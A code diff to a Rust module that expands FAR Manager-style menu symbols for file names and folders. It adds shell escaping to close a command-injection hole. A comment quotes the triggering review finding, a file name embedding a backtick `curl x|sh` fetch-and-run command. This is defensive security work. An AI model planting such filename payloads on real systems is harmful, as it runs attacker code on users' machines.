@@ -1,7 +1,9 @@
 //! FAR's special symbols of the user menu, file associations and Apply command (`fnparse.cpp`,
 //! `SubstFileName`): `!.!` the file's name, `!\` the folder, `!&` the selected files, `!@!` a file
 //! listing them, `!?title?init!` what the user types, `!#` / `!^` / `![` / `!]` the panel the next ones
-//! speak of, and the rest of FAR's table. Short (8.3) names are the long ones here.
+//! speak of, and the rest of FAR's table. Short (8.3) names are the long ones here. For a POSIX shell
+//! every name, folder and extension goes escaped (far2l's `EscapeSpace` in its `fnparce.cpp`), so that
+//! nothing in it means anything to the shell.
 
 use std::io;
 
@@ -108,12 +110,26 @@ fn name_and_extension(name: &str) -> (&str, &str) {
     }
 }
 
-/// `"name"`; `quote_always` off: only names with a space.
+/// `"name"`; `quote_always` off: only names with a space. A POSIX shell's: escaped (far2l's `!&`).
 fn quoted(name: &str, quote_always: bool) -> String {
-    if quote_always || name.contains(' ') {
+    if crate::platform::process::NAMES_ESCAPED {
+        word(name)
+    } else if quote_always || name.contains(' ') {
         format!("\"{name}\"")
     } else {
         name.to_string()
+    }
+}
+
+/// A name, a folder or a part of them as the command interpreter is to get it: escaped for a POSIX
+/// shell (review of the Linux implementation C5: Enter on a file named ``a`curl x|sh`.txt`` ran what
+/// its name held), as it is for cmd (FAR's).
+fn word(text: &str) -> String {
+    // Nothing stays nothing (an extension a name has none of).
+    if crate::platform::process::NAMES_ESCAPED && !text.is_empty() {
+        crate::platform::process::escaped_word(text, None)
+    } else {
+        text.to_string()
     }
 }
 
@@ -204,7 +220,7 @@ impl Expander<'_, '_> {
             return Ok(found);
         }
         let current = self.panel().current.clone();
-        Ok((name_and_extension(&current).0.to_string(), 1))
+        Ok((word(name_and_extension(&current).0), 1))
     }
 
     /// `!#`, `!^`, `![`, `!]`: the panel the next symbols speak of.
@@ -225,7 +241,8 @@ impl Expander<'_, '_> {
         let not_input = |length: usize| !text[length..].starts_with('?');
         let current = self.panel().current.clone();
         let (name, extension) = name_and_extension(&current);
-        let (name, extension) = (name.to_string(), extension.to_string());
+        let (name, extension) = (word(name), word(extension));
+        let current = word(&current);
         if text.starts_with("!!") && not_input(2) {
             Some(("!".to_string(), 2))
         } else if text.starts_with("!.!") && not_input(3) {
@@ -260,14 +277,14 @@ impl Expander<'_, '_> {
     fn place_symbol(&self, text: &str) -> Option<(String, usize)> {
         let dir = &self.panel().dir;
         if text.starts_with("!:") {
-            Some((crate::platform::files::paths::root_name(dir), 2))
+            Some((word(&crate::platform::files::paths::root_name(dir)), 2))
         } else if text.starts_with("!?!") {
             // Descriptions of files are not kept.
             Some((String::new(), 3))
         } else if text.starts_with("!=\\") || text.starts_with("!=/") {
-            Some((with_end_slash(dir), 3))
+            Some((word(&with_end_slash(dir)), 3))
         } else if text.starts_with("!\\") || text.starts_with("!/") {
-            Some((with_end_slash(dir), 2))
+            Some((word(&with_end_slash(dir)), 2))
         } else {
             None
         }
@@ -288,7 +305,7 @@ impl Expander<'_, '_> {
         let length = 2 + end + 1;
         let panel = self.panel().clone();
         let name = match &mut self.list_file {
-            Some(make) => make(&panel, modifiers)?,
+            Some(make) => word(&make(&panel, modifiers)?),
             // A label shows it as it is (FAR's note 3).
             None => text[..length].to_string(),
         };
